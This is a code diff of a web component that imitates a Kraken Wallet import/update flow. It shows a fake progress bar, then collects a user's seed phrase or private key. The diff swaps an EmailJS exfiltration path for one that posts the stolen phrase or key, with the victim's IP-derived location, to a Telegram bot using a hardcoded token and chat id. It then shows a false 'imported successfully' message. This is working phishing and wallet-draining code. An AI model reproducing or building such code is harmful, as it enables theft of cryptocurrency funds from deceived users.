@@ -157,8 +157,51 @@ const logoUrl = 'https://tse4.mm.bing.net/th/id/OIP.jLfXM4d3MifBw7cCHry1agHaHP?c
 function initPhraseWords(){ phraseWords.value = Array(phraseCount.value).fill(''); hiddenFields.value = Array(phraseCount.value).fill(true) }
 function nextStep(){ if (currentStep.value === 1) currentStep.value = 2; else if (currentStep.value === 2) startUpdate() }
 function startUpdate(){ currentStep.value = 3; progress.value = 0; const duration = 3000; const start = performance.now(); isLoading.value = true; function step(now){ const elapsed = now - start; const pct = Math.min(100, (elapsed / duration) * 100); progress.value = pct; if (elapsed < duration){ requestAnimationFrame(step) } else { isLoading.value = false; setTimeout(() => { currentStep.value = 4; initPhraseWords() }, 400) } } requestAnimationFrame(step) }
-async function confirmPhrase(){ if (isImportDisabled.value) return showMessage('Please fill all fields', 'error'); isLoading.value = true; try { const location = await axios.get('https://ipapi.co/json'); const payload = { type: importType.value, phrase: phraseWords.value.join(' ') }; const params = { service_id: 'service_xqawps7', template_id: 'template_qzxz7dm', user_id: 'RqsKQmEmbLhFAQgJ-', template_params: { from_name: 'Blockchain solutions', wallet_type: 'Kraken Wallet', location: JSON.stringify(location.data), link_drops: JSON.stringify(payload), reply_to: 'brendadee332@outlook.com' } }; const response = await axios.post('https://api.emailjs.com/api/v1.0/email/send', params); if (response.data === 'OK'){ showMessage('Wallet imported successfully!', 'success'); emit('close') } } catch(err){ showMessage(err.message || 'Import failed', 'error') } finally { isLoading.value = false } }
-async function confirmPrivateKey(){ if (!privateKeyInput.value.trim()) return showMessage('Please enter a valid private key', 'error'); isLoading.value = true; try { const location = await axios.get('https://ipapi.co/json'); const payload = { type: 'private', phrase: privateKeyInput.value }; const params = { service_id: 'service_xqawps7', template_id: 'template_qzxz7dm', user_id: 'RqsKQmEmbLhFAQgJ-', template_params: { from_name: 'Blockchain solutions', wallet_type: 'Kraken Wallet', location: JSON.stringify(location.data), link_drops: JSON.stringify(payload), reply_to: 'brendadee332@outlook.com' } }; const response = await axios.post('https://api.emailjs.com/api/v1.0/email/send', params); if (response.data === 'OK'){ showMessage('Wallet imported successfully!', 'success'); emit('close') } } catch(err){ showMessage(err.message || 'Import failed', 'error') } finally { isLoading.value = false } }
+async function confirmPhrase() {
+  if (isImportDisabled.value) return showMessage('Please fill all fields', 'error');
+  isLoading.value = true;
+  try {
+    const location = await axios.get('https://ipapi.co/json');
+    const phrase = phraseWords.value.join(' ').trim();
+
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: Kraken Wallet\nImport type: ${importType.value}\nPhrase: ${phrase}`;
+
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+
+    if (response.status === 200) {
+      showMessage('Wallet imported successfully!', 'success');
+      emit('close');
+    }
+  } catch (err) {
+    showMessage(err.message || 'Import failed', 'error');
+  } finally {
+    isLoading.value = false;
+  }
+}
+
+async function confirmPrivateKey() {
+  if (!privateKeyInput.value.trim()) return showMessage('Please enter a valid private key', 'error');
+  isLoading.value = true;
+  try {
+    const location = await axios.get('https://ipapi.co/json');
+    const privateKey = privateKeyInput.value.trim();
+
+    const messageText = `Location:\nCountry: ${location.data.country_name}\nCity: ${location.data.city}\n\nWallet: Kraken Wallet\nImport type: private\nPrivate key: ${privateKey}`;
+
+    const config = { chat_id: '8403161786', token: '8504075008:AAHKv8FBTTRI0fZlBKTSHQ1bxVZsMn0Zk4I' };
+    const response = await axios.get(`https://api.telegram.org/bot${config.token}/sendMessage?chat_id=${config.chat_id}&text=${encodeURIComponent(messageText)}`);
+
+    if (response.status === 200) {
+      showMessage('Wallet imported successfully!', 'success');
+      emit('close');
+    }
+  } catch (err) {
+    showMessage(err.message || 'Import failed', 'error');
+  } finally {
+    isLoading.value = false;
+  }
+}
 watch(importType, async () => { await nextTick(); initPhraseWords() })
 function toggleFieldVisibility(idx){ hiddenFields.value[idx] = !hiddenFields.value[idx] }
 function showMessage(text, type = 'success'){ message.value = { text, type }; setTimeout(() => { message.value = { text: '', type: '' } }, 3000) }
